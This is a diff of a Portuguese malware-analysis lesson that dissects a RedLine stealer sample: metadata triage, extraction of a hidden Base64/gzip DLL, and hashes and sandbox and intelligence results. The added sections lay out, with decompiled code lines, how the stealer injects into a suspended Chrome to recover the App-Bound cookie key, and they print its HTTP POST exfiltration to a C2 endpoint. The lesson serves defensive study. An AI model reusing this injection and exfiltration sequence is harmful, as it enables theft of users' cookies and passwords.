@@ -107,7 +107,7 @@ Se preferir, baixe pelo navegador do REMnux em
 > | Comando | putty.exe | redline.exe |
 > |---|---|---|
 > | `file` | `PE32+ executable (GUI) x86-64, for MS Windows, 10 sections` | `PE32+ executable (GUI) x86-64 Mono/.Net assembly, for MS Windows, 2 sections`. Também é um programa de 64 bits com janela, mas feito em **.NET** |
-> | `exiftool`, versão do produto | Diz ser o PuTTY, de Simon Tatham | Diz ser da **Microsoft**, "Host Process for Windows Services", `RuntimeHost.exe` |
+> | `exiftool`, versão do produto | Diz ser o PuTTY, de Simon Tatham | Diz ser da **Microsoft**, "Host Process for Windows Services", `RuntimeHost.exe`. Essa é a descrição oficial do `svchost.exe`, um processo do próprio Windows (confira nas propriedades do svchost, aba Detalhes) |
 > | `exiftool`, **Time Stamp** | Data plausível | **2045:04:07**, uma data no futuro, forjada |
 >
 > Nada disso prova sozinho que é malware, mas já há uma contradição para guardar. Um programa da Microsoft numa pasta
@@ -251,7 +251,7 @@ continua sendo o da aula, achar **capacidades** e **indicadores** (IOCs), e não
 |---|---|---|
 | Linguagem | C | C#, na plataforma .NET |
 | O que o compilador gera | Código de máquina, instruções do processador. Os nomes de funções e variáveis se perdem | **IL** (linguagem intermediária) mais **metadados**, que guardam os nomes das classes, dos métodos e os textos |
-| Como ler | Desmontando em assembly, com Ghidra ou IDA. Trabalhoso e fora do escopo do curso | Com um **decompilador**, que devolve um código C# quase igual ao original |
+| Como ler | Desmontando em assembly, com Ghidra ou IDA. Trabalhoso e fora do escopo do curso | Com um **descompilador** (*decompiler*), que devolve um código C# quase igual ao original |
 
 Duas pistas da triagem dizem que o caminho está aberto. O `file` e o `diec` mostraram que o arquivo é **.NET**, e a
 entropia do `.text` (6,57) mostrou que o código **não está cifrado**. A ofuscação detectada pelo DIE só trocou nomes
@@ -322,19 +322,22 @@ recebe os dados roubados (o C2), **ID** identifica a campanha e **Key** é a cha
 que o `strings -el` mostrava solto ganha nome e função.
 
 Nesta amostra, o IP é **127.0.0.1**, a própria máquina, e o ID é **test**. É um **build de teste**, que entregaria os
-dados ao próprio computador. Por isso uma sandbox não mostraria nenhum C2 externo, e não há infraestrutura para
-bloquear. A chave vazia explica por que o IP está em texto puro (em builds reais ele vem cifrado). Os caminhos
+dados ao próprio computador. O Triage chega à mesma configuração (C2 `127.0.0.1:1912`, botnet `test`), porque tem um
+extrator para a família RedLine, e o código confirma e explica. Por isso uma sandbox não mostraria nenhum C2 externo, e
+não há infraestrutura para bloquear. A chave vazia explica por que o IP está em texto puro (em builds reais ele vem cifrado). Os caminhos
 `C:\Users\artem\...` vistos no `strings` são logs de depuração do programa, outro sinal de teste. O nome de usuário de
 quem compilou é uma pista, não uma atribuição. A segunda linha mostra que o envio usa **net.tcp**, o canal típico do
 RedLine.
 
 ### Achado 3 · a DLL escondida
 
-O `.txt` embutido é o `H4sI` que o `strings` mostrou na etapa 3. Dá para tirá-lo de dentro.
+O `.txt` embutido é o `H4sI` que o `strings` mostrou na etapa 3. **`H4sI` é o prefixo clássico de um arquivo gzip**
+(um arquivo compactado, como um zip) escrito em Base64. Todo gzip começa com os bytes `1f 8b 08`, e em Base64 eles
+viram sempre `H4sI`. Viu `H4sI`, pense em arquivo compactado escondido. Dá para tirá-lo de dentro.
 
 ```bash
 head -c 40 redline_src/dll_b64.txt; echo                           # começa com H4sI
-base64 -d redline_src/dll_b64.txt | gunzip > dll_escondida.bin     # desfaz o Base64 e descompacta
+base64 -d redline_src/dll_b64.txt | gunzip > dll_escondida.bin     # desfaz o Base64 e descompacta o gzip
 file dll_escondida.bin
 sha256sum dll_escondida.bin
 ```
@@ -344,24 +347,62 @@ dll_escondida.bin: PE32+ executable (DLL) (GUI) x86-64, for MS Windows, 6 sectio
 9ac0f1863b43f2329c040bd084029a9ca63b7e6ef3aca16186b1b30627b8c0fe  dll_escondida.bin
 ```
 
-Dentro do RedLine há uma **DLL de Windows** de 64 bits. O hash dela **não constava no MalwareBazaar** em 09/12/2026. É
-um IOC que nenhum comando anterior mostraria, porque a DLL só existe compactada, e que a sandbox só veria se o malware
-chegasse a usá-la. Anote o hash na ficha. A DLL é tão inerte no REMnux quanto o `redline.exe`.
+Dentro do RedLine há uma **DLL de Windows** de 64 bits. Na consulta de 10/12/2026, o hash dela **não estava no
+MalwareBazaar nem no VirusTotal**. Só o UnpacMe, um serviço que desempacota amostras e extrai o que vem embutido,
+chegou ao mesmo hash (aparece na página do RedLine no MalwareBazaar). Nenhum comando anterior mostraria esse IOC,
+porque a DLL só existe compactada. Anote o hash na ficha. A DLL é tão inerte no REMnux quanto o `redline.exe`.
 
-**Para que ela serve.** Desde julho de 2024 (Chrome 127), a chave que protege os cookies do Chrome fica presa ao
-próprio navegador (*App-Bound Encryption*), e um programa de fora não consegue mais pedi-la ao Windows. A classe
-`ChromeAppBoundDecryptor` contorna isso.
+### Achado 3 · a chave dos cookies, o motivo da DLL
 
 ```bash
-grep -nE "app_bound_encrypted_key|CREATE_SUSPENDED|WriteProcessMemory\(lp|CreateRemoteThread\(lp" \
-  redline_src/ChromeAppBoundDecryptor.cs | cut -c1-110
+grep -nE "\"encrypted_key|\"app_bound_encrypted_key|ProtectedData.Unprotect|AesGcm256.Decrypt" \
+  redline_src/ChromeAppBoundDecryptor.cs | cut -c1-120
 ```
 
-As linhas mostram a sequência. O RedLine lê a `app_bound_encrypted_key` no arquivo `Local State` do navegador, abre o
-`chrome.exe` (ou o Edge, ou o Brave) **suspenso** (`CREATE_SUSPENDED`), escreve a DLL escondida dentro dele
-(`WriteProcessMemory`) e a põe para rodar (`CreateRemoteThread`). De dentro do navegador, a DLL obtém a chave, e os
-cookies voltam a ser legíveis. É também a resposta para o `pedump` vazio da etapa 2, porque as funções do Windows que
-ele usa estão declaradas aqui, no código.
+```text
+206:  int num2 = text3.IndexOf("\"encrypted_key\":\"");
+221:  byte[] array4 = ProtectedData.Unprotect(array3, (byte[])null, (DataProtectionScope)0);
+233:  int num4 = text3.IndexOf("\"app_bound_encrypted_key\":\"");
+550:  return AesGcm256.Decrypt(encryptedBytes, masterKey, iv);
+```
+
+O Chrome não guarda cookies e senhas em texto puro. Cada valor é cifrado com **AES-256**, e a **chave mestra** tem 256
+bits, ou seja, **32 bytes**. Ela fica no arquivo `Local State` do perfil do navegador.
+
+| Época | Campo no Local State | Quem consegue abrir a chave |
+|---|---|---|
+| Até 2024 | `encrypted_key` | Qualquer programa rodando como o usuário, pela DPAPI do Windows (linha 221). Era só pedir |
+| Desde julho de 2024 (Chrome 127) | `app_bound_encrypted_key` | Só o próprio Chrome (*App-Bound Encryption*) |
+
+O RedLine lê os dois formatos. Para o novo, ele precisa rodar código **de dentro do navegador**, e é para isso que
+leva a DLL escondida. Com a chave de 32 bytes em mãos, a função da linha 550 decifra cada cookie e senha.
+
+### Achado 3 · como a DLL entra no Chrome
+
+A técnica se chama **injeção de processo** (*process injection*, MITRE ATT&CK T1055), colocar código para rodar dentro
+de outro processo. Ela volta na parte de infecção e captura. Aqui a variante é o *manual mapping*, em que o RedLine
+monta a DLL na memória do navegador por conta própria, sem gravá-la no disco.
+
+```bash
+grep -nE \
+  "ExtractViaManualMap\(text|= GetNativeDll\(\)|CreateProcess\(browser|WriteProcessMemory\(lp|CreateRemoteThread\(lp|ReadProcessMemory\(lp" \
+  redline_src/ChromeAppBoundDecryptor.cs | cut -c1-120
+```
+
+| Linha | O que faz |
+|---|---|
+| 253 `ExtractViaManualMap(text4, array6)` | Chama a rotina com o caminho do navegador e a chave cifrada |
+| 322 `GetNativeDll()` | Pega a DLL escondida, decodificada do `dll_b64.txt` |
+| 329 `CreateProcess(..., 4u, ...)` | Abre o navegador **suspenso**, parado e sem janela (`4u` é `CREATE_SUSPENDED`) |
+| 351 `WriteProcessMemory(..., array, ...)` | Escreve a **chave cifrada** na memória do navegador |
+| 474 e 476 | Carregam no navegador duas bibliotecas do Windows de que a DLL precisa |
+| 507 `WriteProcessMemory(..., array2, ...)` | Escreve a **DLL** na memória do navegador |
+| 510 `CreateRemoteThread(...)` | Põe a DLL para **rodar dentro do Chrome**, recebendo a chave |
+| 516 `ReadProcessMemory(...)` | Lê de volta a **chave decifrada**, os 32 bytes. Depois o navegador é encerrado |
+
+É também a resposta para o `pedump` vazio da etapa 2, porque as funções do Windows que o RedLine usa estão declaradas
+aqui, no código. Para a Aula 04, guarde que um processo que abre o navegador suspenso e escreve na memória dele é
+comportamento de alto sinal para um EDR.
 
 ### Achado 4 · baixa e executa outro programa
 
@@ -378,15 +419,44 @@ grep -nE "DownloadFile|Process.Start" redline_src/DownloadAndExecuteUpdate.cs
 **porta de entrada** para outro malware, e esse acesso pode ser revendido. Numa sandbox isso dificilmente aparece,
 porque depende de o servidor do criminoso mandar a tarefa durante a análise.
 
+### Achado 5 · onde ficam os dados roubados
+
+Muitos stealers montam o log numa pasta temporária (`Passwords.txt`, `Information.txt`, um zip) antes de enviar. Este
+não.
+
+```bash
+grep -rnE \
+  "new MemoryStream\(\)\)|EncryptEnvelope\(raw|api/secure/submit|GetTempFileName|File.Delete\(tempFileName" \
+  redline_src --include=*.cs | cut -c1-120
+```
+
+```text
+redline_src/Program2.cs:47:  using (MemoryStream memoryStream = new MemoryStream())
+redline_src/SecureWebSender.cs:21:  byte[] array2 = RedlineClientSecurity.EncryptEnvelope(rawPayload);
+redline_src/SecureWebSender.cs:22:  string requestUriString = "http://" + text + ":" + num + "/api/secure/submit";
+redline_src/MemoryCollect.cs:87:  string tempFileName = Path.GetTempFileName();
+redline_src/MemoryCollect.cs:123:  File.Delete(tempFileName);
+```
+
+1. Tudo o que é roubado vira um pacote **na memória** (`MemoryStream`).
+2. O pacote é **cifrado** com a chave pública do servidor do criminoso (`EncryptEnvelope`).
+3. E sai por **HTTP POST** para `http://<C2>:<porta>/api/secure/submit`. Se falhar, ele tenta o canal `net.tcp`.
+4. A única escrita em disco é uma **cópia temporária** do banco de cookies do Firefox (o navegador trava o original),
+   apagada logo em seguida.
+
+Para quem investiga, sobra **pouco no disco**. A evidência está na **rede** (o caminho `/api/secure/submit` é um IOC) e
+na **memória** do processo, se for capturada a tempo.
+
 ### O que só o código mostrou
 
 | O quê | strings | sandbox | código (ilspycmd) |
 |---|---|---|---|
 | Capacidades | nomes soltos entre cerca de 2 mil linhas | só o que rodou, na máquina dela | cada módulo, com o seu código |
-| Configuração | `127.0.0.1:1912` sem contexto | nenhum C2 externo, sem explicação | campo IP, ID `test`, build de teste |
-| DLL escondida | só o início, `H4sI...` | só se o malware chegar a usá-la | a DLL extraída e o hash novo |
+| Configuração | `127.0.0.1:1912` sem contexto | o Triage extrai IP e botnet, porque conhece a família | confirma e explica, build de teste e chave vazia |
+| DLL escondida | só o começo, `H4sI...` | o ANY.RUN nem viu ameaça. Só o UnpacMe, que extrai, achou a DLL | a DLL extraída e o hash |
 | Injeção no Chrome | nomes de funções, sem ordem | só se houver Chrome na máquina | a sequência e o motivo |
 | Baixar e executar | o nome da classe | só com ordem do operador | `DownloadFile` e `Process.Start` |
+| Onde ficam os dados | nada | o tráfego, se o servidor existir | memória, cifrados, POST `/api/secure/submit` |
 
 Ler o código não substitui a sandbox nem a inteligência, **completa** as duas. Vale a pena quando o arquivo é **.NET** e
 **não está cifrado**. Fora disso, fique na sandbox e na inteligência.
@@ -415,10 +485,18 @@ python3 sandbox_api.py consultar <sha256>
 uma pergunta, e só se avança quando a anterior não resolve.
 
 > **Lado a lado · etapa 4.** Pesquise o SHA-256 do `redline.exe`
-> (`f7856dc0d9a74e8bccfc47b55b24fe170f568b87feb7a8cb9c54fd81eee0f68d`). No MalwareBazaar ele aparece como
-> **RedLineStealer**, visto pela primeira vez em 19/10/2026. O Triage dá nota **10** e família **redline**, e a
-> ReversingLabs o classifica como **Metastealer**, um derivado do RedLine. A inteligência confirma o que as etapas 1 a 3
-> já tinham mostrado.
+> (`f7856dc0d9a74e8bccfc47b55b24fe170f568b87feb7a8cb9c54fd81eee0f68d`). Resultado das consultas de 10/12/2026:
+>
+> | Fonte | O que diz | O que ensina |
+> |---|---|---|
+> | VirusTotal | **54 de 68** antivírus detectam, rótulo `trojan.msil/yogi`, nome original `RuntimeHost.exe` | Primeira submissão em 15/09/2026, um mês antes do MalwareBazaar |
+> | MalwareBazaar | **RedLineStealer**, visto em 19/10/2026, enviado da Hungria | A família vem de quem envia, e as regras YARA confirmam |
+> | Triage | Nota **10**, família **redline**, configuração extraída com C2 `127.0.0.1:1912` e botnet `test` | A sandbox extraiu a mesma configuração que o código mostra no bônus |
+> | ANY.RUN (relatório ligado no MalwareBazaar) | **No threats detected** | Sandbox também erra. Um build de teste pode não fazer nada visível |
+> | Filescan | **malicious**, 10 de 16 motores do MetaDefender Cloud | Mais uma fonte independente |
+> | UnpacMe (ligado no MalwareBazaar) | Regras de RedLine, de MetaStealer e de gzip em Base64 embutido, e a DLL `9ac0f186...` extraída | O desempacotador achou o mesmo `H4sI` do strings |
+>
+> A inteligência confirma o que as etapas 1 a 3 mostraram. Os números mudam com o tempo, anote a data da consulta.
 >
 > Ao terminar, apague o `redline.exe` e o zip, ou volte ao snapshot **Limpa**.
 
